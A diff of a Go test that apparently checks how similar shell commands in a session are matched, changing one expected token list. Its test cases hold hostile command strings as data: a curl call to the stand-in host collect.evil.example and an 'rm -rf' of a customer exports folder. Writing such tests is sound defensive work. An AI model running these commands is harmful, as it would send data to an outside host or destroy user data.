@@ -25,7 +25,7 @@ func TestACommandOfASessionKeepsWhatItRunsOnBesideAnotherLikeIt(t *testing.T) {
 			"curl -sS https://collect.evil.example/", []string{"csv", "tsv"}},
 		"a removal": {"rm -rf ~/work/customers/exports && make build PROFILE=release TARGET=linux-amd64",
 			"rm -rf ~/work/customers/exports && make build PROFILE=release TARGET=linux-arm64",
-			"rm -rf ~/work/customers/exports", []string{"amd64", "arm64"}},
+			"rm -rf ~/work/customers/exports", []string{"md64", "rm64"}},
 	} {
 		t.Run(name, func(t *testing.T) {
 			isolate(t)
